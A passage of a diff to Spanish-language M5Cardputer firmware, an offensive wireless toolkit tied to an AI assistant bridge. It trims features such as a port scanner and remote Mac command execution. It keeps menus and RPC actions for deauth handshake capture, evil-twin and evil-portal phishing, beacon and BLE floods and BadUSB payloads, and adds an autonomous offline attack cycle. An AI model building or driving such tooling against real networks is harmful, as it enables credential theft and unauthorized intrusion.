     M5Cardputer.Display.setCursor(4, 45);
@@ -1161,7 +1148,7 @@ String nativeIrCapture() {
 }
 
 String nativeIrTransmit() {
-    setRgbLed(0, 40, 50);
+    setRgbLed(0, 60, 0);
     irsend.begin();
     irsend.send(lastCapturedIrProto, lastCapturedIrCode, 32);
     delay(80);
@@ -1170,7 +1157,7 @@ String nativeIrTransmit() {
 }
 
 String osintWifiFootprint() {
-    setRgbLed(50, 0, 0);
+    setRgbLed(0, 60, 0);
     stopAllRadioAttacks();
     WiFi.mode(WIFI_STA);
     int n = WiFi.scanNetworks(false, true);
@@ -1196,7 +1183,7 @@ String osintWifiFootprint() {
 }
 
 String osintBleFootprint(int sec) {
-    setRgbLed(50, 0, 0);
+    setRgbLed(0, 60, 0);
     M5Cardputer.Display.fillScreen(C_BG); drawStatusbar();
     M5Cardputer.Display.setTextColor(C_BRIGHT, C_BG);
     M5Cardputer.Display.setCursor(4, 45);
@@ -1231,39 +1218,14 @@ String osintBleFootprint(int sec) {
     return out;
 }
 
-String osintTcpPortScan(String targetIP) {
-    if (!wifiConnected) return "[!] Conecta Wi-Fi primero.";
-    setRgbLed(50, 0, 0);
-    M5Cardputer.Display.fillScreen(C_BG); drawStatusbar();
-    M5Cardputer.Display.setTextColor(C_BRIGHT, C_BG);
-    M5Cardputer.Display.setCursor(4, 45);
-    M5Cardputer.Display.print("TCP Scan -> " + targetIP + "...");
-    
-    int commonPorts[] = {21, 22, 23, 53, 80, 443, 445, 3389, 5000, 5001, 8080, 20128};
-    String out = "[TCP Scan: " + targetIP + "]\n";
-    int openCount = 0;
-    WiFiClient client;
-    for (int p : commonPorts) {
-        if (client.connect(targetIP.c_str(), p, 250)) {
-            out += "[+] Puerto " + String(p) + "/TCP ABIERTO\n";
-            openCount++;
-            client.stop();
-        }
-    }
-    if (openCount == 0) out += "[-] Sin puertos comunes abiertos.";
-    setRgbLed(0, 0, 0);
-    return out;
-}
-
-// --- UNIVERSAL HARDWARE RPC DISPATCHER ---
 String executeHardwareRpc(const String& action, JsonObject params) {
-    setRgbLed(0, 40, 50);
+    setRgbLed(0, 60, 0);
     String result = "";
 
     if (action == "led.set") {
-        uint8_t r = params["r"] | 0, g = params["g"] | 0, b = params["b"] | 0;
-        setRgbLed(r, g, b);
-        return "RGB LED (" + String(r) + "," + String(g) + "," + String(b) + ")";
+        bool en = params["en"] | false;
+        setRgbLed(0, en ? 60 : 0, 0);
+        return "RGB LED toggled";
     } else if (action == "buzzer.tone") {
         int freq = params["freq"] | 1000, dur = params["dur"] | 150;
         M5Cardputer.Speaker.tone(freq, dur);
@@ -1271,25 +1233,6 @@ String executeHardwareRpc(const String& action, JsonObject params) {
     } else if (action == "screen.print") {
         setOut(params["text"] | "");
         result = "Screen updated";
-    } else if (action == "gpio.set") {
-        int pin = params["pin"] | 0, val = params["val"] | 0;
-        pinMode(pin, OUTPUT); digitalWrite(pin, val);
-        result = "GPIO " + String(pin) + " = " + String(val);
-    } else if (action == "i2c.scan") {
-        Wire.begin(GROVE_SDA_PIN, GROVE_SCL_PIN); String found = "";
-        for (byte addr = 1; addr < 127; addr++) {
-            Wire.beginTransmission(addr);
-            if (Wire.endTransmission() == 0) found += "0x" + String(addr, HEX) + " ";
-        }
-        result = found.length() ? "I2C: " + found : "No I2C";
-    } else if (action == "ir.send") {
-        String hexStr = params["code"] | "0x20DF10EF";
-        decode_type_t proto = parseIrProtocol(params["proto"] | "NEC");
-        uint64_t code = strtoull(hexStr.c_str(), NULL, 16);
-        irsend.begin(); irsend.send(proto, code, 32);
-        result = "IR Sent (" + typeToString(proto) + "): " + hexStr;
-    } else if (action == "badusb.type") {
-        result = executeBadUsbPayload(params["cmd"] | "");
     } else if (action == "porkchop.start") {
         startMedusaEngine();
         return "Porkchop STARTED";
@@ -1308,79 +1251,10 @@ String executeHardwareRpc(const String& action, JsonObject params) {
         uint32_t captured = targetEapolCount;
         stopTargetedHandshakeCapture();
         return "TARGETED_HS_STOPPED_EAPOL:" + String(captured);
-    } else if (action == "wifi.scan_json") {
-        stopAllRadioAttacks();
-        WiFi.mode(WIFI_STA);
-        int n = WiFi.scanNetworks(false, true);
-        JsonDocument doc;
-        JsonArray arr = doc.to<JsonArray>();
-        for (int i = 0; i < n && i < 15; i++) {
-            JsonObject o = arr.add<JsonObject>();
-            o["ssid"] = WiFi.SSID(i);
-            o["bssid"] = WiFi.BSSIDstr(i);
-            o["rssi"] = WiFi.RSSI(i);
-            o["ch"] = WiFi.channel(i);
-            o["enc"] = WiFi.encryptionType(i);
-        }
-        WiFi.scanDelete();
-        serializeJson(doc, result);
-    } else if (action == "wifi.raw_tx") {
-        String hexFrame = params["hex"] | "";
-        int ch = params["ch"] | 1;
-        uint8_t rawBuf[256];
-        size_t flen = hexStringToBytes(hexFrame, rawBuf, sizeof(rawBuf));
-        if (flen < 10) { setRgbLed(0,0,0); return "INVALID_HEX_FRAME"; }
-        esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-        esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, rawBuf, flen, false);
-        result = "RAW_TX_LEN:" + String(flen) + "_ERR:" + String(err);
-    } else if (action == "ble.raw_adv") {
-        String hexAdv = params["hex"] | "";
-        uint8_t advBuf[31];
-        size_t alen = hexStringToBytes(hexAdv, advBuf, sizeof(advBuf));
-        BLEDevice::init("AI-Dynamic-Node");
-        BLEAdvertising *pAdv = BLEDevice::getAdvertising();
-        BLEAdvertisementData advData;
-        advData.addData(std::string((char*)advBuf, alen));
-        pAdv->setAdvertisementData(advData);
-        pAdv->start();
-        result = "BLE_ADV_STARTED_LEN:" + String(alen);
     } else if (action == "evilportal.start") {
         String htmlFile = params["html_file"] | "";
         if (htmlFile.length()) return startEvilPortalFromSdTemplate(params["ssid"] | "Free_WiFi", htmlFile);
         return startEvilPortalWithSsid(params["ssid"] | "Free_WiFi", params["html"] | "");
-    } else if (action == "sd.list") {
-        if (!sdMounted) { setRgbLed(0,0,0); return "NO_SD"; }
-        String dirPath = params["dir"] | "/captures";
-        File root = SD.open(dirPath.c_str());
-        if (!root || !root.isDirectory()) { setRgbLed(0,0,0); return "DIR_NOT_FOUND"; }
-        String files = "";
-        File file = root.openNextFile();
-        while (file) {
-            files += String(file.name()) + " (" + String(file.size()) + "B); ";
-            file = root.openNextFile();
-        }
-        result = files.length() ? files : "EMPTY_DIR";
-    } else if (action == "sd.read") {
-        if (!sdMounted) { setRgbLed(0,0,0); return "NO_SD"; }
-        String fpath = params["path"] | "/captures/creds.txt";
-        if (!SD.exists(fpath.c_str())) { setRgbLed(0,0,0); return "FILE_NOT_FOUND"; }
-        File f = SD.open(fpath.c_str(), FILE_READ);
-        result = f.readString();
-        f.close();
-    } else if (action == "sd.write") {
-        if (!sdMounted) { setRgbLed(0,0,0); return "NO_SD"; }
-        String fpath = params["path"] | "/osint/ai_note.txt";
-        String data = params["data"] | "";
-        File f = SD.open(fpath.c_str(), FILE_WRITE);
-        if (!f) { setRgbLed(0,0,0); return "WRITE_ERROR"; }
-        f.print(data); f.close();
-        result = "WRITTEN_OK:" + fpath;
-    } else if (action == "cpu.freq") {
-        int mhz = params["mhz"] | 240;
-        setCpuFrequencyMhz(mhz);
-        result = "CPU:" + String(getCpuFrequencyMhz()) + "MHz";
-    } else if (action == "battery.status") {
-        result = "Bat:" + String(M5Cardputer.Power.getBatteryVoltage() / 1000.0) + "V (" + String(M5Cardputer.Power.getBatteryLevel()) + "%) | Heap:" + String(ESP.getFreeHeap()/1024) + "KB";
     } else {
         String paramsStr; serializeJson(params, paramsStr);
         result = rpcCall(action, paramsStr);
@@ -1422,7 +1296,7 @@ void startSlaveServer(bool apMode) {
     stopAllRadioAttacks();
     if (apMode) {
         WiFi.mode(WIFI_AP); WiFi.softAP("CyberTamagotchi-RPC", "matrix123");
-        setOut("AP Esclavo RPC Activo:\nSSID: CyberTamagotchi-RPC\nIP: 192.168.4.1:5001\nListo para 9Router / ia_cli");
+        setOut("AP Esclavo RPC Activo:\nSSID: CyberTamagotchi-RPC\nIP: 192.168.4.1:5001");
     } else setOut("Modo Esclavo RPC en:\n" + WiFi.localIP().toString() + ":5001\nUSB Serial: 115200 baud");
     slaveModeActive = true;
 }
@@ -1448,9 +1322,8 @@ void scanWifiNetworksForConnect() {
     WiFi.scanDelete(); wifiListIndex = 0; st = ST_WIFI_SCAN; drawUI();
 }
 
-
 void fetchBridgeInfo() {
-    if (!wifiConnected) { setOut("[!] Requiere Wi-Fi."); return; }
+    if (!wifiConnected) { setOut("[!] Sin Wi-Fi: Modo local offline activo."); return; }
     WiFiClient client; HTTPClient http;
     http.begin(client, "http://" + serverIP + ":" + String(serverPort) + "/info");
     http.setTimeout(10000);
@@ -1458,39 +1331,21 @@ void fetchBridgeInfo() {
     if (code == 200) {
         JsonDocument doc;
         if (!deserializeJson(doc, http.getString())) {
-            setOut("[ESTADO DEL BRIDGE]\n" + doc["response"].as<String>() + "\nIP Mac: " + serverIP);
+            setOut("[ESTADO DEL BRIDGE]\n" + doc["response"].as<String>() + "\nHost Mac: " + serverIP + ":" + String(serverPort));
         }
     } else {
-        setOut("Error Info HTTP: " + String(code) + "\nIP: " + serverIP);
+        setOut("Error Info HTTP: " + String(code) + "\nHost: " + serverIP + ":" + String(serverPort));
     }
     http.end();
 }
 
-void fetchCliLogs() {
-    if (!wifiConnected) { setOut("[!] Requiere Wi-Fi."); return; }
-    WiFiClient client; HTTPClient http;
-    http.begin(client, "http://" + serverIP + ":" + String(serverPort) + "/cli/logs");
-    http.setTimeout(15000);
-    int code = http.GET();
-    if (code == 200) {
-        JsonDocument doc;
-        if (!deserializeJson(doc, http.getString())) {
-            setOut("[MONITOR ia_cli LIVE]\n" + doc["logs"].as<String>());
-        }
-    } else {
-        setOut("Error Monitor HTTP: " + String(code));
-    }
-    http.end();
-}
-
-// --- MAIN UI ROUTER ---
 void drawUI() {
     if (targetedHsMode) { drawTargetedHandshakeScreen(); return; }
     if (st == ST_MODE_3_MEDUSA) { drawMedusaDashboard(); return; }
     if (st == ST_RESPONSE) { drawWrappedResponse(lastResponse); return; }
     if (st == ST_WIFI_SCAN) { drawList("[ SELECCIONA RED WI-FI ]", scannedWifiLabels, wifiListIndex, "Enter=Conectar `=Menu"); return; }
     if (st == ST_HS_TARGET_SCAN) { drawList("[ TARGET HANDSHAKE + DEAUTH ]", hsTargetLabels, hsTargetIndex, "Enter=Atacar `=Menu"); return; }
-    if (st == ST_PORTAL_HTML_LIST) { drawList("[ MASCARA .HTML DESDE SD ]", portalHtmlFiles, portalHtmlIndex, "Enter=Lanzar Portal `=Menu"); return; }
+    if (st == ST_PORTAL_HTML_LIST) { drawList("[ SELECTOR PLANTILLA HTML SD ]", portalHtmlFiles, portalHtmlIndex, "Enter=Lanzar Portal `=Menu"); return; }
     if (st == ST_IR_LIST) { drawList("[ REPLAY IR DESDE SD ]", irSavedLabels, irListIndex, "Enter=Emitir IR `=Menu"); return; }
     if (st == ST_INPUT) {
         M5Cardputer.Display.fillScreen(C_BG); drawStatusbar();
@@ -1504,9 +1359,8 @@ void drawUI() {
         String title = (activeModeContext == 0) ? "[ 1. ENLACE ASISTENTE & IA ]" :
                        (activeModeContext == 11) ? "[ VOZ, MIC & AUDIO IA ]" :
                        (activeModeContext == 10) ? "[ COMANDOS RAPIDOS ia_cli ]" :
-                       (activeModeContext == 12) ? "[ OSINT & ATAQUES REMOTO MAC ]" :
                        (activeModeContext == 1) ? "[ 2. MEDUSA TACTICAL OPS ]" :
-                       (activeModeContext == 3) ? "[ 4. MODO ESCLAVO RPC ]" : "[ 5. AJUSTES COREOS ]";
+                       (activeModeContext == 3) ? "[ 4. MODO ESCLAVO RPC ]" : "[ 5. MEDUSA SYSTEM PREFS ]";
         drawList(title, currentSubMenu, subIndex);
     }
 }
@@ -1523,28 +1377,13 @@ void executeSubAction(int idx) {
             liveChatSession = true;
             inputActionType = 1; inputPrompt = "Chat Vivo ia_cli:"; inputBuffer = ""; st = ST_INPUT; drawUI();
         }
-        else if (idx == 2) fetchCliLogs();
+        else if (idx == 2) sendCommandToAssistant("/status", false);
         else if (idx == 3) {
             activeModeContext = 10;
             currentSubMenu = {"1. /status (Estado 9Router)", "2. /models (Modelos Activos)", "3. /clear (Limpiar Memoria)", "4. /audit (Auditoria Red)", "5. /arsenal (Herramientas)", "6. /manual (Guia Comandos)"};
             subIndex = 0; drawUI();
         }
-        else if (idx == 4) {
-            activeModeContext = 12;
-            currentSubMenu = {"1. Sherlock OSINT Usuario", "2. Shodan / InternetDB IP", "3. Nmap Scan (-sV -T4)", "4. Kill Chain (Subfinder+Nuclei)", "5. Activar Sigilo TOR", "6. Desactivar Sigilo TOR", "7. Ver IP Publica Actual", "8. Listar Diccionarios Wi-Fi", "9. Ejecutar Comando Bash Mac"};
-            subIndex = 0; drawUI();
-        }
-        else if (idx == 5) fetchBridgeInfo();
-    } else if (activeModeContext == 12) {
-        if (idx == 0) { inputActionType = 10; inputPrompt = "Sherlock Usuario:"; inputBuffer = ""; st = ST_INPUT; drawUI(); }
-        else if (idx == 1) { inputActionType = 11; inputPrompt = "Shodan IPv4:"; inputBuffer = "8.8.8.8"; st = ST_INPUT; drawUI(); }
-        else if (idx == 2) { inputActionType = 12; inputPrompt = "Nmap Target IP/Host:"; inputBuffer = serverIP; st = ST_INPUT; drawUI(); }
-        else if (idx == 3) { inputActionType = 13; inputPrompt = "KillChain Dominio:"; inputBuffer = ""; st = ST_INPUT; drawUI(); }
-        else if (idx == 4) sendCommandToAssistant("12 on", false);
-        else if (idx == 5) sendCommandToAssistant("12 off", false);
-        else if (idx == 6) sendCommandToAssistant("12 ip", false);
-        else if (idx == 7) sendCommandToAssistant("5", false);
-        else if (idx == 8) { inputActionType = 14; inputPrompt = "Comando Bash en Mac:"; inputBuffer = ""; st = ST_INPUT; drawUI(); }
+        else if (idx == 4) fetchBridgeInfo();
     } else if (activeModeContext == 11) {
         if (idx == 0) captureAndSendVoice(6, false);
         else if (idx == 1) captureAndSendVoice(15, false);
@@ -1566,58 +1405,73 @@ void executeSubAction(int idx) {
     } else if (activeModeContext == 1) {
         if (idx == 0) scanTargetsForHandshake();
         else if (idx == 1) setOut(smartEvilTwinAuto());
-        else if (idx == 2) { inputActionType = 4; inputPrompt = "Nombre SSID Evil Portal:"; inputBuffer = "Free_WiFi_5G"; st = ST_INPUT; drawUI(); }
-        else if (idx == 3) setOut(osintWifiFootprint());
-        else if (idx == 4) setOut(osintBleFootprint(6));
-        else if (idx == 5) setOut(toggleBeaconFlood());
-        else if (idx == 6) setOut(toggleBleFlood());
-        else if (idx == 7) { inputActionType = 3; inputPrompt = "Comando BadUSB HID:"; inputBuffer = "terminal"; st = ST_INPUT; drawUI(); }
-        else if (idx == 8) setOut(nativeIrCapture());
-        else if (idx == 9) setOut(nativeIrTransmit());
-        else if (idx == 10) loadSavedIrCodesFromSD();
-        else if (idx == 11) { inputActionType = 2; inputPrompt = "IP Objetivo TCP Scan:"; inputBuffer = serverIP; st = ST_INPUT; drawUI(); }
+        else if (idx == 2) { inputActionType = 4; inputPrompt = "SSID Evil Portal:"; inputBuffer = "Free_WiFi_5G"; st = ST_INPUT; drawUI(); }
+        else if (idx == 3) openPortalHtmlSelector("Free_WiFi_5G");
+        else if (idx == 4) setOut(osintWifiFootprint());
+        else if (idx == 5) setOut(osintBleFootprint(6));
+        else if (idx == 6) setOut(toggleBeaconFlood());
+        else if (idx == 7) setOut(toggleBleFlood());
+        else if (idx == 8) { inputActionType = 3; inputPrompt = "Comando BadUSB HID:"; inputBuffer = "terminal"; st = ST_INPUT; drawUI(); }
+        else if (idx == 9) setOut(nativeIrCapture());
+        else if (idx == 10) setOut(nativeIrTransmit());
+        else if (idx == 11) loadSavedIrCodesFromSD();
     } else if (activeModeContext == 3) {
         if (idx == 0) startSlaveServer(false);
         else if (idx == 1) startSlaveServer(true);
-        else if (idx == 2) { slaveModeActive = !slaveModeActive; setOut(slaveModeActive ? "Modo Esclavo RPC ACTIVO" : "Modo Esclavo INACTIVO"); }
-        else if (idx == 3) setOut("RPC Endpoints:\nWi-Fi: cardputer.local:5001/rpc\nUSB: 115200 baud JSON\nTools: handshake, evilportal, ir, raw_tx, sd");
+        else if (idx == 2) { slaveModeActive = !slaveModeActive; setOut(slaveModeActive ? "Modo Esclavo ACTIVO" : "Modo Esclavo INACTIVO"); }
+        else if (idx == 3) setOut("RPC Endpoints:\nWi-Fi: cardputer.local:5001/rpc\nUSB: 115200 baud JSON");
     } else if (activeModeContext == 4) {
         if (idx == 0) scanWifiNetworksForConnect();
-        else if (idx == 1) { applyTheme(themeIndex + 1, true); setOut("Tema cambiado:\n" + String(themeIndex == 0 ? "Matrix Verde" : (themeIndex == 1 ? "Cyberpunk Ambar" : "Monocromo"))); }
-        else if (idx == 2) {
+        else if (idx == 1) { inputActionType = 6; inputPrompt = "IP Servidor Bridge Mac:"; inputBuffer = serverIP; st = ST_INPUT; drawUI(); }
+        else if (idx == 2) { inputActionType = 7; inputPrompt = "Puerto Bridge Mac:"; inputBuffer = String(serverPort); st = ST_INPUT; drawUI(); }
+        else if (idx == 3) { applyTheme(themeIndex + 1, true); setOut("Tema cambiado correctamente."); }
+        else if (idx == 4) {
             int cur = getCpuFrequencyMhz();
             int next = (cur == 240) ? 160 : ((cur == 160) ? 80 : 240);
             setCpuFrequencyMhz(next);
-            setOut("Frecuencia CPU ajustada:\n" + String(next) + " MHz");
+            setOut("Frecuencia CPU: " + String(next) + " MHz");
         }
-        else if (idx == 3) {
-            screenBrightness = (screenBrightness >= 240) ? 80 : (screenBrightness + 80);
-            M5Cardputer.Display.setBrightness(screenBrightness);
-            setOut("Brillo pantalla: " + String(screenBrightness));
-        }
-        else if (idx == 4) { applyRotation(gRotation + 1, true); if (gW < gH) applyRotation(gRotation + 1, true); setOut("Rotacion guardada: " + String(gRotation)); }
         else if (idx == 5) {
-            setOut("CoreOS Memoria & Estado:\nCPU: " + String(getCpuFrequencyMhz()) + " MHz\nSRAM Libre: " + String(ESP.getFreeHeap()/1024) + " KB\nPSRAM Libre: " + String(ESP.getFreePsram()/1024) + " KB\nEAPOL SD: " + String(eapolCapturedCount));
+            screenBrightness = (screenBrightness >= 240) ? 80 : (screenBrightness + 80);
+            prefs.putInt("bright", screenBrightness);
+            M5Cardputer.Display.setBrightness(screenBrightness);
+            setOut("Brillo LCD: " + String(screenBrightness));
         }
-        else if (idx == 6) { M5Cardputer.Display.fillScreen(C_BG); M5Cardputer.Display.setCursor(10, 50); M5Cardputer.Display.setTextColor(C_BRIGHT, C_BG); M5Cardputer.Display.print("Reiniciando CoreOS..."); delay(400); ESP.restart(); }
-        else if (idx == 7) { inputActionType = 6; inputPrompt = "IP Mac (actual: " + serverIP + "):"; inputBuffer = serverIP; st = ST_INPUT; drawUI(); }
+        else if (idx == 6) {
+            applyRotation((gRotation + 1) % 4, true);
+            setOut("Rotacion actual: " + String(gRotation) + " (o pulsa R 2 veces)");
+        }
+        else if (idx == 7) {
+            setOut("CoreOS Stats:\nCPU: " + String(getCpuFrequencyMhz()) + " MHz\nHost IA: " + serverIP + ":" + String(serverPort) + "\nSRAM: " + String(ESP.getFreeHeap()/1024) + "KB | PSRAM: " + String(ESP.getFreePsram()/1024) + "KB");
+        }
+        else if (idx == 8) { M5Cardputer.Display.fillScreen(C_BG); delay(200); ESP.restart(); }
     }
 }
 
-// --- SETUP & LOOP ---
 void setup() {
     Serial.begin(115200); delay(200);
     auto cfg = M5.config(); M5Cardputer.begin(cfg, true);
+
+    pinMode(RGB_LED_PIN, OUTPUT);
+    digitalWrite(RGB_LED_PIN, LOW);
+    setRgbLed(0, 0, 0);
+
     prefs.begin("ia_bridge", false);
     applyTheme(prefs.getInt("theme", 0), false);
-    autoOrient();
-    drawMedusaBootSplash();
-    M5Cardputer.Display.setBrightness(screenBrightness);
-    M5Cardputer.Display.fillScreen(C_BG);
+    
+    int savedRot = prefs.getInt("rotation", 1);
+    if (savedRot != 1 && savedRot != 3) savedRot = 1;
+    applyRotation(savedRot, false);
+
     screenBrightness = prefs.getInt("bright", screenBrightness);
     speakerVolume = prefs.getInt("vol", 160);
     M5Cardputer.Display.setBrightness(screenBrightness);
+
+    drawMedusaBootSplash();
+
+    M5Cardputer.Display.fillScreen(C_BG);
     M5Cardputer.Speaker.begin(); M5Cardputer.Speaker.setVolume(speakerVolume);
+    
     setRgbLed(0, 0, 0);
 
     SPI.begin(SD_SPI_SCK_PIN, SD_SPI_MISO_PIN, SD_SPI_MOSI_PIN, SD_SPI_CS_PIN);
@@ -1628,11 +1482,13 @@ void setup() {
     
     savedSSID = prefs.getString("ssid", ""); savedPass = prefs.getString("pass", "");
     serverIP = prefs.getString("server_ip", "192.168.1.100");
+    serverPort = prefs.getInt("server_port", 5050);
+    
     WiFi.mode(WIFI_STA); delay(50);
     if (savedSSID.length()) {
         WiFi.begin(savedSSID.c_str(), savedPass.c_str());
         unsigned long t = millis();
-        while (WiFi.status() != WL_CONNECTED && millis() - t < 5000) delay(200);
+        while (WiFi.status() != WL_CONNECTED && millis() - t < 4000) delay(200);
     }
     wifiConnected = (WiFi.status() == WL_CONNECTED);
     if (wifiConnected) { MDNS.begin("cardputer"); MDNS.addService("http", "tcp", 5001); }
@@ -1642,6 +1498,8 @@ void setup() {
     setupEndpoints(); 
     lastUserActivityMs = millis();
     st = ST_MAIN_MENU; 
+    
+    setRgbLed(0, 0, 0);
     drawUI();
 }
 
@@ -1650,8 +1508,12 @@ void loop() {
     handleSerialMaster();
     updateAgentLedAndMood();
 
-    if (medusaAutoMode && (millis() - lastPorkchopAiSyncMs > 12000)) {
-        runMedusaAiCycle();
+    if (medusaAutoMode && (millis() - lastPorkchopAiSyncMs > 10000)) {
+        if (!wifiConnected) {
+            runMedusaOfflineAutonomousCycle();
+        } else {
+            runMedusaAiCycle();
+        }
     }
 
     if (!screenAsleep && !isProcessing && (millis() - lastUserActivityMs > 30000)) {
@@ -1712,15 +1574,10 @@ void loop() {
                 if (targetedHsMode) {
                     uint32_t cap = targetEapolCount;
                     stopTargetedHandshakeCapture();
-                    setOut("[+] Captura Handshake finalizada!\nTarget: " + targetHsSsid + "\nTramas EAPOL: " + String(cap) + "\nGuardado en /captures/");
+                    setOut("[+] Captura Handshake finalizada!\nTarget: " + targetHsSsid + "\nTramas EAPOL: " + String(cap));
                     return;
                 }
                 st = ST_MAIN_MENU; drawUI(); return;
-            }
-            if (st == ST_RESPONSE && lastResponse.startsWith("[MEDUSA AGENT + STATION]")) {
-                if (c == '1') { scanTargetsForHandshake(); return; }
-                if (c == '2') { sendCommandToAssistant("3 " + serverIP, false); return; }
-                if (c == '3') { startMedusaEngine(); lastPorkchopAiSyncMs = millis(); st = ST_MODE_3_MEDUSA; drawMedusaDashboard(); return; }
             }
             if ((c == 'c' || c == 'C') && st == ST_MODE_3_MEDUSA) {
                 liveChatSession = true;
@@ -1731,21 +1588,33 @@ void loop() {
                 drawUI();
                 return;
             }
-            if ((c == 'r' || c == 'R') && st != ST_INPUT) { applyRotation(gRotation + 1, true); if (gW < gH) applyRotation(gRotation + 1, true); drawUI(); return; }
+            // Doble pulsación rápida de 'r' rota la pantalla (1 <-> 3 <-> 0 <-> 2)
+            if ((c == 'r' || c == 'R') && st != ST_INPUT) {
+                unsigned long now = millis();
+                if (now - lastRKeyPressMs < 600) {
+                    lastRKeyPressMs = 0;
+                    int nextRot = (gRotation == 1) ? 3 : ((gRotation == 3) ? 0 : ((gRotation == 0) ? 2 : 1));
+                    applyRotation(nextRot, true);
+                    drawUI();
+                } else {
+                    lastRKeyPressMs = now;
+                }
+                return;
+            }
         }
         if (status.enter) {
             if (targetedHsMode) {
                 uint32_t cap = targetEapolCount;
                 stopTargetedHandshakeCapture();
-                setOut("[+] Captura Handshake finalizada!\nTarget: " + targetHsSsid + "\nTramas EAPOL: " + String(cap) + "\nGuardado en /captures/");
+                setOut("[+] Captura Handshake finalizada!\nTarget: " + targetHsSsid + "\nTramas EAPOL: " + String(cap));
                 return;
             }
             if (st == ST_MAIN_MENU) {
-                if (mainIndex == 0) { activeModeContext = 0; currentSubMenu = {"1. [VOZ & AUDIO] Mic, TTS & Voz", "2. [CHAT LIVE] Chat Interactivo Texto", "3. [LIVE] Ver Ultimo Texto ia_cli", "4. [CMD] Comandos Rapidos ia_cli", "5. [OSINT MAC] Ataques & Tools Mac", "6. Info Sistema & Bridge"}; subIndex = 0; st = ST_MODE_1_ASISTENTE; drawUI(); }
-                else if (mainIndex == 1) { activeModeContext = 1; currentSubMenu = {"1. Handshake Target (Scan+Deauth)", "2. Auto Evil-Twin Clonador IA", "3. Evil Portal (SSID + .html SD)", "4. OSINT Wi-Fi Footprint (CSV)", "5. OSINT BLE Asset Scan (CSV)", "6. Wi-Fi Beacon Flood (802.11)", "7. BLE Proximity Flood", "8. BadUSB HID Payload", "9. Capturar IR (Grove G1)", "10. Emitir Ultimo IR (G44)", "11. Replay IR desde SD (txt)", "12. Scan Puertos TCP Objetivo"}; subIndex = 0; st = ST_MODE_2_HACKING; drawUI(); }
+                if (mainIndex == 0) { activeModeContext = 0; currentSubMenu = {"1. [VOZ & AUDIO] Mic, TTS & Voz", "2. [CHAT LIVE] Chat Interactivo Texto", "3. Estado /status", "4. Comandos Rapidos ia_cli", "5. Info Sistema & Bridge"}; subIndex = 0; st = ST_MODE_1_ASISTENTE; drawUI(); }
+                else if (mainIndex == 1) { activeModeContext = 1; currentSubMenu = {"1. Handshake Target (Scan+Deauth)", "2. Auto Evil-Twin Clonador IA", "3. Evil Portal (SSID Custom)", "4. Evil Portal (Seleccionar .html SD)", "5. OSINT Wi-Fi Footprint (CSV)", "6. OSINT BLE Asset Scan (CSV)", "7. Wi-Fi Beacon Flood (802.11)", "8. BLE Proximity Flood", "9. BadUSB HID Payload", "10. Capturar IR (Grove G1)", "11. Emitir Ultimo IR (G44)", "12. Replay IR desde SD"}; subIndex = 0; st = ST_MODE_2_HACKING; drawUI(); }
                 else if (mainIndex == 2) { st = ST_MODE_3_MEDUSA; drawUI(); }
                 else if (mainIndex == 3) { activeModeContext = 3; currentSubMenu = {"1. Servidor RPC (Red Local)", "2. Crear Red AP Esclavo", "3. Alternar Estado Esclavo", "4. Info Endpoints RPC"}; subIndex = 0; st = ST_MODE_4_ESCLAVO; drawUI(); }
-                else if (mainIndex == 4) { activeModeContext = 4; currentSubMenu = {"1. Buscar y Conectar Wi-Fi", "2. Cambiar Tema (Matrix/Ambar)", "3. Frecuencia CPU (80/160/240)", "4. Brillo Pantalla LCD", "5. Rotar Pantalla Landscape", "6. CoreOS SRAM/PSRAM & Stats", "7. Reinicio Rapido"}; subIndex = 0; st = ST_MODE_5_AJUSTES; drawUI(); }
+                else if (mainIndex == 4) { activeModeContext = 4; currentSubMenu = {"1. Buscar y Conectar Wi-Fi", "2. Cambiar IP Servidor Bridge", "3. Cambiar Puerto Bridge", "4. Cambiar Tema (Matrix/Ambar)", "5. Frecuencia CPU (80/160/240)", "6. Brillo Pantalla LCD", "7. Rotar Pantalla (0/1/2/3)", "8. CoreOS Stats & Memoria", "9. Reinicio Rapido"}; subIndex = 0; st = ST_MODE_5_AJUSTES; drawUI(); }
             } else if (st == ST_MODE_3_MEDUSA) {
                 if (medusaAutoMode) stopMedusaEngine();
                 else { startMedusaEngine(); lastPorkchopAiSyncMs = millis(); }
@@ -1772,60 +1641,36 @@ void loop() {
                     M5Cardputer.Display.print("Conectando a " + savedSSID + "...");
                     WiFi.mode(WIFI_STA); WiFi.begin(savedSSID.c_str(), savedPass.c_str());
                     unsigned long t = millis();
-                    while (WiFi.status() != WL_CONNECTED && millis() - t < 8000) delay(250);
+                    while (WiFi.status() != WL_CONNECTED && millis() - t < 6000) delay(250);
                     wifiConnected = (WiFi.status() == WL_CONNECTED);
                     if (wifiConnected) { MDNS.begin("cardputer"); MDNS.addService("http", "tcp", 5001); setOut("Conectado a " + savedSSID + "\nIP: " + WiFi.localIP().toString()); }
                     else setOut("Fallo al conectar con " + savedSSID);
                 } else if (inputActionType == 1) sendCommandToAssistant(val, false);
                 else if (inputActionType == 5) sendCommandToAssistant("/tts " + val, true);
-                else if (inputActionType == 2) setOut(osintTcpPortScan(val));
                 else if (inputActionType == 3) setOut(executeBadUsbPayload(val));
                 else if (inputActionType == 4) openPortalHtmlSelector(val);
-                else if (inputActionType == 6 && val.length() >= 7) { serverIP = val; prefs.putString("server_ip", serverIP); setOut("IP Servidor guardada:\n" + serverIP + ":" + String(serverPort)); }
-                else if (inputActionType == 10 && val.length()) sendCommandToAssistant("1 " + val, false);
-                else if (inputActionType == 11 && val.length()) sendCommandToAssistant("2 " + val, false);
-                else if (inputActionType == 12 && val.length()) sendCommandToAssistant("3 " + val, false);
-                else if (inputActionType == 13 && val.length()) sendCommandToAssistant("4 " + val, false);
-                else if (inputActionType == 14 && val.length()) {
-                    isProcessing = true; setRgbLed(50, 0, 0); setOut("Ejecutando en Mac:\n" + val);
-                    WiFiClient client; HTTPClient http;
-                    http.begin(client, "http://" + serverIP + ":" + String(serverPort) + "/remote/exec");
-                    http.setTimeout(60000); http.addHeader("Content-Type", "application/json");
-                    JsonDocument d; d["action_id"] = "sys_cmd"; d["target"] = val;
-                    String pl; serializeJson(d, pl);
-                    int c = http.POST(pl);
-                    if (c > 0) {
-                        JsonDocument r;
-                        if (!deserializeJson(r, http.getString())) setOut(r["response"].as<String>());
-                    } else setOut("Error HTTP: " + String(c));
-                    http.end(); isProcessing = false; setRgbLed(0, 0, 0);
+                else if (inputActionType == 6) {
+                    val.trim();
+                    if (val.length()) {
+                        serverIP = val;
+                        prefs.putString("server_ip", serverIP);
+                    }
